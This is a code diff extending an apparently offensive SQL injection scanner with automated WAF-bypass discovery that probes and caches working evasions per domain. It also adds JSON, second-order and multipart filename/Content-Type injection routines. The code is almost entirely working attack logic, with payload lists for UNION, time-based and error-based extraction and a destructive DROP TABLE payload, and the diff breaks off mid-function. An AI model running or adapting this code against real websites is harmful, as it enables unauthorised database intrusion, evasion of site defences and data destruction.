@@ -745,6 +745,120 @@ class SQLiScanner:
                 logger.debug(f"comment injection bypass: {e}")
         return list(set(encoded))
 
+    # v5.0: Active WAF bypass verification cache
+    _waf_bypass_cache: Dict[str, Optional[str]] = {}  # url_domain → working_technique_name
+
+    async def _find_working_waf_bypass(self, url: str, param_name: str,
+                                        session: aiohttp.ClientSession,
+                                        waf_name: str) -> Optional[str]:
+        """v5.0: Active WAF bypass verification loop.
+        
+        Instead of blindly applying bypass techniques and hoping, we actively
+        test each technique with a canary payload and verify which one actually
+        gets past the WAF. The working technique is cached per domain.
+        
+        Returns the working bypass technique name, or None if all fail.
+        """
+        from urllib.parse import urlparse
+        domain = urlparse(url).netloc
+        cache_key = f"{domain}:{waf_name}"
+        
+        # Check cache first
+        if cache_key in self._waf_bypass_cache:
+            return self._waf_bypass_cache[cache_key]
+        
+        # Canary payload — should trigger WAF if not bypassed
+        canary = "' OR 1=1-- -"
+        
+        # First, verify the WAF actually blocks the canary
+        base, params = self._parse_url(url)
+        if not params or param_name not in params:
+            return None
+        
+        test_params = params.copy()
+        test_params[param_name] = str(params[param_name]) + canary
+        
+        blocked = False
+        try:
+            async with self.semaphore:
+                async with session.get(
+                    base, params=test_params,
+                    allow_redirects=True, ssl=False, proxy=self.proxy,
+                    timeout=aiohttp.ClientTimeout(total=10)
+                ) as resp:
+                    body = await resp.text(errors="ignore")
+                    if resp.status in (403, 406, 429, 503) or any(
+                        sig in body.lower() for sig in [
+                            "access denied", "blocked", "forbidden",
+                            "not acceptable", "waf", "firewall",
+                            "security", "captcha", "challenge"
+                        ]
+                    ):
+                        blocked = True
+        except Exception:
+            blocked = True
+        
+        if not blocked:
+            # WAF didn't block canary — no bypass needed
+            self._waf_bypass_cache[cache_key] = "none_needed"
+            return "none_needed"
+        
+        # Test each bypass technique individually
+        bypass_techniques = {}
+        
+        # Collect all bypass functions
+        waf_info = self.WAF_BYPASS_PAYLOADS.get(waf_name, {})
+        for i, encoder in enumerate(waf_info.get("encodings", [])):
+            bypass_techniques[f"waf_{waf_name}_enc_{i}"] = encoder
+        
+        for name, func in self.EVASION_TECHNIQUES.items():
+            bypass_techniques[f"evasion_{name}"] = func
+        
+        if HAS_ADVANCED:
+            # Unicode normalization
+            bypass_techniques["unicode_norm"] = lambda p: WAFBypassArsenal.unicode_normalization_bypass(p)[0] if WAFBypassArsenal.unicode_normalization_bypass(p) else p
+            bypass_techniques["comment_inj"] = lambda p: WAFBypassArsenal.comment_injection_variants(p)[0] if WAFBypassArsenal.comment_injection_variants(p) else p
+        
+        # Test each technique
+        for technique_name, encoder in bypass_techniques.items():
+            try:
+                bypassed_canary = encoder(canary)
+                if bypassed_canary == canary:
+                    continue  # No change, skip
+                
+                test_params = params.copy()
+                test_params[param_name] = str(params[param_name]) + bypassed_canary
+                
+                async with self.semaphore:
+                    async with session.get(
+                        base, params=test_params,
+                        allow_redirects=True, ssl=False, proxy=self.proxy,
+                        timeout=aiohttp.ClientTimeout(total=10)
+                    ) as resp:
+                        body = await resp.text(errors="ignore")
+                        
+                        # If we DON'T get a block response, this bypass works!
+                        if resp.status not in (403, 406, 429, 503) and not any(
+                            sig in body.lower() for sig in [
+                                "access denied", "blocked", "forbidden",
+                                "waf", "firewall", "captcha", "challenge"
+                            ]
+                        ):
+                            logger.info(
+                                f"✅ WAF bypass found for {domain} ({waf_name}): "
+                                f"{technique_name}"
+                            )
+                            self._waf_bypass_cache[cache_key] = technique_name
+                            return technique_name
+            except Exception as e:
+                logger.debug(f"WAF bypass test error ({technique_name}): {e}")
+                continue
+        
+        # No bypass worked
+        logger.warning(f"❌ No WAF bypass found for {domain} ({waf_name})")
+        self._waf_bypass_cache[cache_key] = None
+        return None
+
     # ══════════════════════════ COOKIE EXTRACTION ══════════════════════════
 
     async def extract_cookies(self, url: str, session: aiohttp.ClientSession) -> CookieJar:
@@ -1738,22 +1852,24 @@ class SQLiScanner:
                                         waf_name: str = None) -> List[SQLiResult]:
         """Test JSON body parameter injection.
         
-        Many modern APIs accept JSON bodies. Tests each key for SQLi.
+        v5.0: Multi-technique JSON injection engine:
+        1. Error-based — detect DBMS errors in response
+        2. Boolean-blind — compare true/false condition response diffs
+        3. Time-based — measure response delay with SLEEP/WAITFOR
+        4. Nested object mutation — inject into {"user":{"id":"PAYLOAD"}}
+        5. Array injection — inject into {"ids":["1","PAYLOAD"]}
         """
         import json as json_module
         results = []
         
-        # Standard JSON payloads to test
-        json_test_payloads = [
-            "'",
-            "' OR '1'='1",
-            "1 OR 1=1",
-            "' AND SLEEP(3)-- -",
-            "1' AND '1'='1",
-        ]
+        headers = {
+            "User-Agent": self.user_agent,
+            "Content-Type": "application/json",
+            "Accept": "application/json",
+        }
         
-        # Common JSON body shapes to test
-        json_bodies = [
+        # ---- Step 1: Probe the endpoint to learn its JSON schema ----
+        probe_bodies = [
             {"username": "test", "password": "test"},
             {"email": "test@test.com", "password": "test"},
             {"id": "1", "action": "view"},
@@ -1764,53 +1880,213 @@ class SQLiScanner:
             {"query": "test"},
         ]
         
-        headers = {
-            "User-Agent": self.user_agent,
-            "Content-Type": "application/json",
-            "Accept": "application/json",
-        }
+        # Try to get a baseline response with a clean body
+        baseline_body = None
+        baseline_resp = None
+        baseline_status = None
+        baseline_len = 0
         
-        for json_body in json_bodies:
-            for key in json_body:
-                for payload in json_test_payloads:
-                    try:
-                        test_body = json_body.copy()
-                        test_body[key] = str(test_body[key]) + payload
-                        
-                        if waf_name:
-                            bypasses = self._apply_waf_bypass(payload, waf_name)
-                            test_body[key] = str(json_body[key]) + bypasses[0]
-                        
-                        async with self.semaphore:
-                            async with session.post(
-                                url, json=test_body, headers=headers,
-                                allow_redirects=True, ssl=False, proxy=self.proxy
-                            ) as resp:
-                                body = await resp.text(errors="ignore")
-                        
-                        dbms = self._detect_dbms(body)
-                        if dbms:
-                            result = SQLiResult(
-                                url=url,
-                                parameter=f"JSON:{key}",
-                                vulnerable=True,
-                                injection_type="error",
-                                dbms=dbms,
-                                technique=f"JSON body injection",
-                                payload_used=f'{key}={payload}',
-                                confidence=0.85,
-                                injection_point="post",
-                            )
-                            logger.info(f"JSON body SQLi! {url} key={key} dbms={dbms}")
-                            results.append(result)
-                            break  # Found for this key, move to next body
-                    except Exception as e:
-                        logger.debug(f"JSON injection error: {e}")
-                        continue
-                if results:
-                    break  # Found in this body shape
+        for json_body in probe_bodies:
+            try:
+                async with self.semaphore:
+                    async with session.post(
+                        url, json=json_body, headers=headers,
+                        allow_redirects=True, ssl=False, proxy=self.proxy
+                    ) as resp:
+                        baseline_resp = await resp.text(errors="ignore")
+                        baseline_status = resp.status
+                        baseline_len = len(baseline_resp)
+                        if resp.status < 500:
+                            baseline_body = json_body
+                            break
+            except Exception:
+                continue
+        
+        if baseline_body is None:
+            baseline_body = probe_bodies[0]
+        
+        # ---- Step 2: Generate injection targets (flat + nested + array) ----
+        injection_targets = []
+        
+        # Flat keys
+        for key in baseline_body:
+            injection_targets.append(("flat", key, None))
+        
+        # Nested objects: wrap each value in a sub-object
+        for key in baseline_body:
+            injection_targets.append(("nested", key, "id"))
+            injection_targets.append(("nested", key, "value"))
+        
+        # Array injection
+        for key in baseline_body:
+            injection_targets.append(("array", key, 0))
+        
+        # ---- Step 3: Test each target with multiple techniques ----
+        
+        # Error-based payloads
+        error_payloads = [
+            "'",
+            "' OR '1'='1",
+            "1 OR 1=1",
+            "1' AND '1'='1",
+            "1' UNION SELECT NULL-- -",
+            "1'); DROP TABLE test-- -",
+        ]
+        
+        # Boolean-blind payload pairs (true_payload, false_payload)
+        bool_pairs = [
+            ("' OR '1'='1' -- -", "' OR '1'='2' -- -"),
+            ("1 OR 1=1", "1 OR 1=2"),
+            ("' OR 1=1-- -", "' OR 1=2-- -"),
+            ("1' AND 1=1-- -", "1' AND 1=2-- -"),
+        ]
+        
+        # Time-based payloads (payload, expected_delay)
+        time_payloads = [
+            ("' AND SLEEP(3)-- -", 3),
+            ("1; WAITFOR DELAY '0:0:3'-- -", 3),
+            ("' AND (SELECT * FROM (SELECT(SLEEP(3)))a)-- -", 3),
+            ("1' AND pg_sleep(3)-- -", 3),
+        ]
+        
+        def _build_injected_body(target_type, key, sub_key, payload, base_body):
+            """Build the JSON body with injection payload."""
+            body = base_body.copy()
+            if target_type == "flat":
+                body[key] = str(base_body.get(key, "1")) + payload
+            elif target_type == "nested":
+                body[key] = {sub_key: str(base_body.get(key, "1")) + payload}
+            elif target_type == "array":
+                body[key] = [str(base_body.get(key, "1")) + payload]
+            return body
+        
+        async def _send_json(body):
+            """Send a JSON request and return (status, text, elapsed)."""
+            import time as time_mod
+            try:
+                async with self.semaphore:
+                    t0 = time_mod.monotonic()
+                    async with session.post(
+                        url, json=body, headers=headers,
+                        allow_redirects=True, ssl=False, proxy=self.proxy,
+                        timeout=aiohttp.ClientTimeout(total=15)
+                    ) as resp:
+                        text = await resp.text(errors="ignore")
+                        elapsed = time_mod.monotonic() - t0
+                        return resp.status, text, elapsed
+            except asyncio.TimeoutError:
+                return 0, "", 15.0
+            except Exception:
+                return -1, "", 0
+        
+        for target_type, key, sub_key in injection_targets:
+            if results:
+                break  # One confirmed finding per URL is enough
+            
+            target_label = f"JSON:{key}" if target_type == "flat" else f"JSON:{key}.{sub_key}" if target_type == "nested" else f"JSON:{key}[]"
+            
+            # --- Technique 1: Error-based ---
+            for payload in error_payloads:
+                if waf_name:
+                    bypasses = self._apply_waf_bypass(payload, waf_name)
+                    payload = bypasses[0]
+                
+                body = _build_injected_body(target_type, key, sub_key, payload, baseline_body)
+                status, text, elapsed = await _send_json(body)
+                
+                if status <= 0:
+                    continue
+                
+                dbms = self._detect_dbms(text)
+                if dbms:
+                    results.append(SQLiResult(
+                        url=url, parameter=target_label, vulnerable=True,
+                        injection_type="error", dbms=dbms,
+                        technique=f"JSON {target_type} body injection",
+                        payload_used=f'{key}={payload}',
+                        confidence=0.85, injection_point="post",
+                    ))
+                    logger.info(f"JSON error-based SQLi! {url} target={target_label} dbms={dbms}")
+                    break
+            
             if results:
                 break
+            
+            # --- Technique 2: Boolean-blind ---
+            for true_payload, false_payload in bool_pairs:
+                if waf_name:
+                    true_payload = self._apply_waf_bypass(true_payload, waf_name)[0]
+                    false_payload = self._apply_waf_bypass(false_payload, waf_name)[0]
+                
+                true_body = _build_injected_body(target_type, key, sub_key, true_payload, baseline_body)
+                false_body = _build_injected_body(target_type, key, sub_key, false_payload, baseline_body)
+                
+                _, true_text, _ = await _send_json(true_body)
+                _, false_text, _ = await _send_json(false_body)
+                
+                if not true_text or not false_text:
+                    continue
+                
+                # Compare: true and false conditions should produce different responses
+                true_len = len(true_text)
+                false_len = len(false_text)
+                
+                # Response length difference > 10% suggests boolean-blind
+                if true_len > 0 and false_len > 0:
+                    ratio = abs(true_len - false_len) / max(true_len, false_len)
+                    
+                    # Also check if true response differs from baseline
+                    baseline_diff = abs(true_len - baseline_len) / max(true_len, baseline_len, 1) if baseline_len else 0
+                    
+                    if ratio > 0.10 and true_text != false_text:
+                        # Verify with a second pair to reduce false positives
+                        verify_true = _build_injected_body(target_type, key, sub_key, "' OR 'a'='a' -- -", baseline_body)
+                        verify_false = _build_injected_body(target_type, key, sub_key, "' OR 'a'='b' -- -", baseline_body)
+                        _, vt_text, _ = await _send_json(verify_true)
+                        _, vf_text, _ = await _send_json(verify_false)
+                        
+                        if vt_text and vf_text and vt_text != vf_text:
+                            # Determine which DBMS by checking error patterns in either response
+                            dbms = self._detect_dbms(true_text) or self._detect_dbms(false_text) or "unknown"
+                            results.append(SQLiResult(
+                                url=url, parameter=target_label, vulnerable=True,
+                                injection_type="boolean",
+                                dbms=dbms,
+                                technique=f"JSON {target_type} boolean-blind",
+                                payload_used=f'{key}: true={true_payload} false={false_payload} (diff={ratio:.0%})',
+                                confidence=0.78, injection_point="post",
+                            ))
+                            logger.info(f"JSON boolean-blind SQLi! {url} target={target_label} diff={ratio:.0%}")
+                            break
+            
+            if results:
+                break
+            
+            # --- Technique 3: Time-based ---
+            for payload, expected_delay in time_payloads:
+                if waf_name:
+                    payload = self._apply_waf_bypass(payload, waf_name)[0]
+                
+                body = _build_injected_body(target_type, key, sub_key, payload, baseline_body)
+                _, _, elapsed = await _send_json(body)
+                
+                if elapsed >= (expected_delay * 0.7):
+                    # Verify: send again to confirm it's not just a slow endpoint
+                    clean_body = baseline_body.copy()
+                    _, _, clean_elapsed = await _send_json(clean_body)
+                    
+                    if elapsed > clean_elapsed * 2 and elapsed >= (expected_delay * 0.6):
+                        dbms = "mysql" if "SLEEP" in payload else "mssql" if "WAITFOR" in payload else "postgresql" if "pg_sleep" in payload else "unknown"
+                        results.append(SQLiResult(
+                            url=url, parameter=target_label, vulnerable=True,
+                            injection_type="time",
+                            dbms=dbms,
+                            technique=f"JSON {target_type} time-based blind",
+                            payload_used=f'{key}={payload} (delay={elapsed:.1f}s)',
+                            confidence=0.72, injection_point="post",
+                        ))
+                        logger.info(f"JSON time-based SQLi! {url} target={target_label} delay={elapsed:.1f}s")
+                        break
         
         return results
 
@@ -2085,6 +2361,24 @@ class SQLiScanner:
                                 break
                 except Exception as e:
                     logger.debug(f"HPP bypass failed: {e}")
+
+            # ═══ 9. Multipart Injection (always as additional vector) ═══
+            if not results:
+                try:
+                    multipart_results = await self.test_multipart_injection(url, session, waf_name)
+                    results.extend(multipart_results)
+                except Exception as e:
+                    logger.debug(f"Multipart injection test failed: {e}")
+
+            # ═══ 10. Second-Order SQLi (native — when URL matches store patterns) ═══
+            if not results:
+                url_path = urlparse(url).path.lower()
+                if self._STORE_PATTERNS.search(url_path):
+                    try:
+                        second_order_results = await self.test_second_order_injection(url, session, waf_name)
+                        results.extend(second_order_results)
+                    except Exception as e:
+                        logger.debug(f"Second-order SQLi test failed: {e}")
         
         except Exception as e:
             logger.error(f"Scan error for {url}: {e}")
@@ -2160,3 +2454,549 @@ class SQLiScanner:
                     "all": jar.cookies,
                 })
         return cookie_list
+
+    # ══════════════════════════ SECOND-ORDER SQLi ══════════════════════════
+
+    # URL path keywords that indicate a "store" endpoint
+    _STORE_PATTERNS = re.compile(
+        r"(register|signup|sign.?up|profile|comment|feedback|contact|upload|update|edit|settings|account|subscribe|review|testimonial|message|post|create|new|add|submit|save)",
+        re.I,
+    )
+
+    # Retrieve endpoints to check after injecting into a store endpoint
+    _RETRIEVE_PATHS = [
+        "/profile", "/account", "/user", "/users", "/admin", "/dashboard",
+        "/settings", "/search?q=test", "/members", "/comments", "/reviews",
+        "/list", "/view", "/me", "/myaccount", "/userinfo",
+    ]
+
+    # Second-order payloads — designed to be stored then trigger on retrieval
+    _SECOND_ORDER_PAYLOADS = [
+        "' OR 1=1-- -",
+        "admin'-- -",
+        "' UNION SELECT NULL,NULL,NULL-- -",
+        "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+        "' AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -",
+        "'; WAITFOR DELAY '0:0:3'-- -",
+        "'; SELECT SLEEP(3)-- -",
+        "1'; SELECT pg_sleep(3)-- -",
+        "test' AND '1'='1",
+        "admin' OR '1'='1",
+    ]
+
+    async def test_second_order_injection(self, url: str, session: aiohttp.ClientSession,
+                                           waf_name: str = None, params: dict = None) -> List[SQLiResult]:
+        """Test for second-order SQL injection.
+
+        Injects SQLi payloads into store endpoints (registration, profile update, etc.),
+        then checks retrieve endpoints (profile view, user list, admin) for evidence
+        that the stored payload executed (SQL errors, time delays, behavioural changes).
+
+        Args:
+            url: Target URL (should be a store endpoint or base URL)
+            session: aiohttp client session
+            waf_name: Optional WAF name for bypass payloads
+            params: Optional dict of extra parameters
+
+        Returns:
+            List of SQLiResult for any second-order findings
+        """
+        results = []
+
+        try:
+            parsed = urlparse(url)
+            base_url = f"{parsed.scheme}://{parsed.netloc}"
+
+            # 1. Discover store forms on the page
+            forms = await self.discover_post_params(url, session)
+            if not forms:
+                # Try building a minimal POST with common field names
+                forms = [{
+                    "action": url,
+                    "method": "POST",
+                    "params": {"username": "testuser", "email": "test@test.com",
+                               "password": "Test123!", "name": "Test User",
+                               "comment": "test", "message": "hello"},
+                    "hidden_params": {},
+                }]
+
+            # 2. Collect baseline from retrieve endpoints
+            retrieve_baselines: Dict[str, Tuple[str, float]] = {}
+            for path in self._RETRIEVE_PATHS:
+                retrieve_url = urljoin(base_url, path)
+                try:
+                    body, elapsed = await self._fetch(retrieve_url, session)
+                    if body and len(body) > 50:
+                        retrieve_baselines[retrieve_url] = (
+                            hashlib.md5(body.encode(errors="ignore")).hexdigest(),
+                            elapsed,
+                        )
+                except Exception:
+                    continue
+
+            if not retrieve_baselines:
+                logger.debug(f"Second-order: no accessible retrieve endpoints for {url}")
+                return results
+
+            # 3. Inject payloads into store forms
+            for form in forms[:3]:  # Limit to first 3 forms
+                action_url = form.get("action", url)
+                method = form.get("method", "POST").upper()
+                form_params = {**form.get("hidden_params", {}), **form.get("params", {})}
+
+                if not form_params:
+                    continue
+
+                for payload in self._SECOND_ORDER_PAYLOADS:
+                    effective_payload = payload
+                    if waf_name:
+                        bypasses = self._apply_waf_bypass(payload, waf_name)
+                        if bypasses:
+                            effective_payload = bypasses[0]
+
+                    # Inject payload into each text field
+                    for field_name in list(form_params.keys()):
+                        inject_data = form_params.copy()
+                        inject_data[field_name] = str(inject_data.get(field_name, "")) + effective_payload
+
+                        try:
+                            headers = {"User-Agent": self.user_agent}
+                            async with self.semaphore:
+                                if method == "POST":
+                                    async with session.post(
+                                        action_url, data=inject_data, headers=headers,
+                                        allow_redirects=True, ssl=False, proxy=self.proxy,
+                                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                    ) as resp:
+                                        store_body = await resp.text(errors="ignore")
+                                        store_status = resp.status
+                                else:
+                                    test_url = self._build_url(action_url, {k: [v] for k, v in inject_data.items()})
+                                    async with session.get(
+                                        test_url, headers=headers,
+                                        allow_redirects=True, ssl=False, proxy=self.proxy,
+                                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                    ) as resp:
+                                        store_body = await resp.text(errors="ignore")
+                                        store_status = resp.status
+
+                            # Skip if the store itself blocked us
+                            if store_status in (403, 429, 503):
+                                continue
+
+                        except asyncio.TimeoutError:
+                            continue
+                        except Exception as e:
+                            logger.debug(f"Second-order store inject error: {e}")
+                            continue
+
+                        # Small delay to let the app process the stored data
+                        await asyncio.sleep(0.5)
+
+                        # 4. Check retrieve endpoints for evidence
+                        for retrieve_url, (baseline_hash, baseline_time) in retrieve_baselines.items():
+                            try:
+                                body, elapsed = await self._fetch(retrieve_url, session)
+                                if not body:
+                                    continue
+
+                                # Check A: SQL error in retrieve response
+                                dbms = self._detect_dbms(body)
+                                if dbms:
+                                    result = SQLiResult(
+                                        url=url,
+                                        parameter=field_name,
+                                        vulnerable=True,
+                                        injection_type="second_order",
+                                        dbms=dbms,
+                                        technique="second_order_stored_error",
+                                        payload_used=effective_payload,
+                                        confidence=0.85,
+                                        injection_point="post",
+                                    )
+                                    logger.info(
+                                        f"Second-order SQLi (error)! store={action_url} field={field_name} "
+                                        f"retrieve={retrieve_url} dbms={dbms}"
+                                    )
+                                    results.append(result)
+                                    return results  # High confidence, stop early
+
+                                # Check B: Time delay on retrieve (stored SLEEP/WAITFOR triggered)
+                                if elapsed > 0 and baseline_time > 0:
+                                    if elapsed >= baseline_time + 2.5:
+                                        result = SQLiResult(
+                                            url=url,
+                                            parameter=field_name,
+                                            vulnerable=True,
+                                            injection_type="second_order",
+                                            dbms="",
+                                            technique="second_order_stored_time",
+                                            payload_used=effective_payload,
+                                            confidence=0.65,
+                                            injection_point="post",
+                                        )
+                                        logger.info(
+                                            f"Second-order SQLi (time)! store={action_url} field={field_name} "
+                                            f"retrieve={retrieve_url} delay={elapsed:.2f}s vs baseline={baseline_time:.2f}s"
+                                        )
+                                        results.append(result)
+
+                                # Check C: Behavioural change (content hash differs)
+                                current_hash = hashlib.md5(body.encode(errors="ignore")).hexdigest()
+                                if current_hash != baseline_hash:
+                                    if any(marker in body for marker in ["SQL syntax", "mysql", "CONCAT", "version()", "UNION SELECT"]):
+                                        result = SQLiResult(
+                                            url=url,
+                                            parameter=field_name,
+                                            vulnerable=True,
+                                            injection_type="second_order",
+                                            dbms=self._detect_dbms(body) or "",
+                                            technique="second_order_stored_behaviour",
+                                            payload_used=effective_payload,
+                                            confidence=0.60,
+                                            injection_point="post",
+                                        )
+                                        logger.info(
+                                            f"Second-order SQLi (behaviour)! store={action_url} field={field_name} "
+                                            f"retrieve={retrieve_url}"
+                                        )
+                                        results.append(result)
+
+                            except Exception as e:
+                                logger.debug(f"Second-order retrieve check error: {e}")
+                                continue
+
+                    # If we already found a result, stop testing more payloads on this form
+                    if results:
+                        break
+                if results:
+                    break
+
+        except Exception as e:
+            logger.error(f"Second-order SQLi scan error for {url}: {e}")
+
+        return results
+
+    # ══════════════════════════ MULTIPART INJECTION ══════════════════════════
+
+    # Multipart filename payloads
+    _MULTIPART_FILENAME_PAYLOADS = [
+        "file'; SLEEP(5)-- -.jpg",
+        "file' OR '1'='1-- -.jpg",
+        "file' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -.jpg",
+        "file' AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -.jpg",
+        "file'; WAITFOR DELAY '0:0:5'-- -.jpg",
+        "file' UNION SELECT NULL,NULL,NULL-- -.jpg",
+        'file"; SLEEP(5)-- -.jpg',
+        'file" OR "1"="1-- -.jpg',
+    ]
+
+    # Content-Type payloads
+    _MULTIPART_CONTENT_TYPE_PAYLOADS = [
+        "image/jpeg'; SLEEP(5)-- -",
+        "image/jpeg' OR '1'='1",
+        "image/jpeg' AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -",
+        "application/octet-stream'; WAITFOR DELAY '0:0:5'-- -",
+    ]
+
+    # Regular field payloads for multipart forms
+    _MULTIPART_FIELD_PAYLOADS = [
+        "' OR '1'='1-- -",
+        "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+        "' AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -",
+        "'; SLEEP(5)-- -",
+        "'; WAITFOR DELAY '0:0:5'-- -",
+        "1 OR 1=1",
+        "admin'-- -",
+    ]
+
+    async def test_multipart_injection(self, url: str, session: aiohttp.ClientSession,
+                                        waf_name: str = None, params: dict = None) -> List[SQLiResult]:
+        """Inject SQLi payloads into multipart/form-data fields.
+
+        Tests three injection vectors:
+        1. Filename field - SQL in the uploaded filename
+        2. Content-Type header - SQL in the part Content-Type
+        3. Regular text fields - SQL in standard form fields alongside a file upload
+
+        Args:
+            url: Target URL (upload endpoint or any form endpoint)
+            session: aiohttp client session
+            waf_name: Optional WAF name for bypass payloads
+            params: Optional dict of extra parameters
+
+        Returns:
+            List of SQLiResult for any multipart injection findings
+        """
+        results = []
+
+        try:
+            # 1. Get baseline response
+            baseline_body, baseline_time = await self._fetch(url, session)
+            baseline_hash = hashlib.md5(baseline_body.encode(errors="ignore")).hexdigest() if baseline_body else ""
+
+            headers = {"User-Agent": self.user_agent}
+
+            # 2. Test filename injection
+            for payload_filename in self._MULTIPART_FILENAME_PAYLOADS:
+                try:
+                    effective_payload = payload_filename
+                    if waf_name:
+                        sql_part = payload_filename.split(".jpg")[0]
+                        bypasses = self._apply_waf_bypass(sql_part, waf_name)
+                        if bypasses:
+                            effective_payload = bypasses[0] + ".jpg"
+
+                    form_data = aiohttp.FormData()
+                    form_data.add_field(
+                        "file",
+                        b"GIF89a\x01\x00\x01\x00\x00\xff\x00,\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x00;",
+                        filename=effective_payload,
+                        content_type="image/jpeg",
+                    )
+                    form_data.add_field("submit", "Upload")
+                    if params:
+                        for k, v in params.items():
+                            form_data.add_field(k, str(v))
+
+                    start = time.time()
+                    async with self.semaphore:
+                        async with session.post(
+                            url, data=form_data, headers=headers,
+                            allow_redirects=True, ssl=False, proxy=self.proxy,
+                            timeout=aiohttp.ClientTimeout(total=max(self.timeout, 20)),
+                        ) as resp:
+                            body = await resp.text(errors="ignore")
+                            elapsed = time.time() - start
+
+                    # Error-based detection
+                    dbms = self._detect_dbms(body)
+                    if dbms:
+                        result = SQLiResult(
+                            url=url,
+                            parameter="multipart:filename",
+                            vulnerable=True,
+                            injection_type="error",
+                            dbms=dbms,
+                            technique="multipart_filename_injection",
+                            payload_used=effective_payload,
+                            confidence=0.85,
+                            injection_point="post",
+                        )
+                        logger.info(f"Multipart filename SQLi! {url} dbms={dbms} payload={effective_payload}")
+                        results.append(result)
+                        return results
+
+                    # Time-based detection
+                    if baseline_time > 0 and elapsed >= baseline_time + 4.0:
+                        result = SQLiResult(
+                            url=url,
+                            parameter="multipart:filename",
+                            vulnerable=True,
+                            injection_type="time",
+                            dbms="",
+                            technique="multipart_filename_time",
+                            payload_used=effective_payload,
+                            confidence=0.70,
+                            injection_point="post",
+                        )
+                        logger.info(f"Multipart filename SQLi (time)! {url} delay={elapsed:.2f}s")
+                        results.append(result)
+
+                except asyncio.TimeoutError:
+                    if "SLEEP" in payload_filename.upper() or "WAITFOR" in payload_filename.upper():
+                        result = SQLiResult(
+                            url=url,
+                            parameter="multipart:filename",
+                            vulnerable=True,
+                            injection_type="time",
+                            dbms="",
+                            technique="multipart_filename_time_timeout",
+                            payload_used=payload_filename,
+                            confidence=0.55,
+                            injection_point="post",
+                        )
+                        logger.info(f"Multipart filename SQLi (timeout)! {url}")
+                        results.append(result)
+                except Exception as e:
+                    logger.debug(f"Multipart filename injection error: {e}")
+                    continue
+
+            # 3. Test Content-Type injection
+            for ct_payload in self._MULTIPART_CONTENT_TYPE_PAYLOADS:
+                try:
+                    effective_ct = ct_payload
+                    if waf_name:
+                        bypasses = self._apply_waf_bypass(ct_payload, waf_name)
+                        if bypasses:
+                            effective_ct = bypasses[0]
+
+                    form_data = aiohttp.FormData()
+                    form_data.add_field(
+                        "file",
+                        b"GIF89a\x01\x00\x01\x00\x00\xff\x00,\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x00;",
+                        filename="test.jpg",
+                        content_type=effective_ct,
+                    )
+                    form_data.add_field("submit", "Upload")
+                    if params:
+                        for k, v in params.items():
+                            form_data.add_field(k, str(v))
+
+                    start = time.time()
+                    async with self.semaphore:
+                        async with session.post(
+                            url, data=form_data, headers=headers,
+                            allow_redirects=True, ssl=False, proxy=self.proxy,
+                            timeout=aiohttp.ClientTimeout(total=max(self.timeout, 20)),
+                        ) as resp:
+                            body = await resp.text(errors="ignore")
+                            elapsed = time.time() - start
+
+                    dbms = self._detect_dbms(body)
+                    if dbms:
+                        result = SQLiResult(
+                            url=url,
+                            parameter="multipart:content-type",
+                            vulnerable=True,
+                            injection_type="error",
+                            dbms=dbms,
+                            technique="multipart_content_type_injection",
+                            payload_used=effective_ct,
+                            confidence=0.80,
+                            injection_point="post",
+                        )
+                        logger.info(f"Multipart Content-Type SQLi! {url} dbms={dbms}")
+                        results.append(result)
+                        return results
+
+                    if baseline_time > 0 and elapsed >= baseline_time + 4.0:
+                        result = SQLiResult(
+                            url=url,
+                            parameter="multipart:content-type",
+                            vulnerable=True,
+                            injection_type="time",
+                            dbms="",
+                            technique="multipart_content_type_time",
+                            payload_used=effective_ct,
+                            confidence=0.65,
+                            injection_point="post",
+                        )
+                        logger.info(f"Multipart Content-Type SQLi (time)! {url} delay={elapsed:.2f}s")
+                        results.append(result)
+
+                except asyncio.TimeoutError:
+                    if "SLEEP" in ct_payload.upper() or "WAITFOR" in ct_payload.upper():
+                        result = SQLiResult(
+                            url=url,
+                            parameter="multipart:content-type",
+                            vulnerable=True,
+                            injection_type="time",
+                            dbms="",
+                            technique="multipart_content_type_time_timeout",
+                            payload_used=ct_payload,
+                            confidence=0.50,
+                            injection_point="post",
+                        )
+                        results.append(result)
+                except Exception as e:
+                    logger.debug(f"Multipart content-type injection error: {e}")
+                    continue
+
+            # 4. Test regular field injection in multipart context
+            field_names = list((params or {}).keys())
+            if not field_names:
+                field_names = ["username", "name", "email", "comment", "title", "description", "search"]
+
+            for field_name in field_names[:5]:
+                for payload in self._MULTIPART_FIELD_PAYLOADS:
+                    try:
+                        effective_payload = payload
+                        if waf_name:
+                            bypasses = self._apply_waf_bypass(payload, waf_name)
+                            if bypasses:
+                                effective_payload = bypasses[0]
+
+                        form_data = aiohttp.FormData()
+                        form_data.add_field(
+                            "file",
+                            b"GIF89a\x01\x00\x01\x00\x00\xff\x00,\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x00;",
+                            filename="test.jpg",
+                            content_type="image/jpeg",
+                        )
+                        form_data.add_field(field_name, f"test{effective_payload}")
+                        form_data.add_field("submit", "Upload")
+                        if params:
+                            for k, v in params.items():
+                                if k != field_name:
+                                    form_data.add_field(k, str(v))
+
+                        start = time.time()
+                        async with self.semaphore:
+                            async with session.post(
+                                url, data=form_data, headers=headers,
+                                allow_redirects=True, ssl=False, proxy=self.proxy,
+                                timeout=aiohttp.ClientTimeout(total=max(self.timeout, 20)),
+                            ) as resp:
+                                body = await resp.text(errors="ignore")
+                                elapsed = time.time() - start
+
+                        dbms = self._detect_dbms(body)
+                        if dbms:
+                            result = SQLiResult(
+                                url=url,
+                                parameter=f"multipart:{field_name}",
+                                vulnerable=True,
+                                injection_type="error",
+                                dbms=dbms,
+                                technique="multipart_field_injection",
+                                payload_used=effective_payload,
+                                confidence=0.85,
+                                injection_point="post",
+                            )
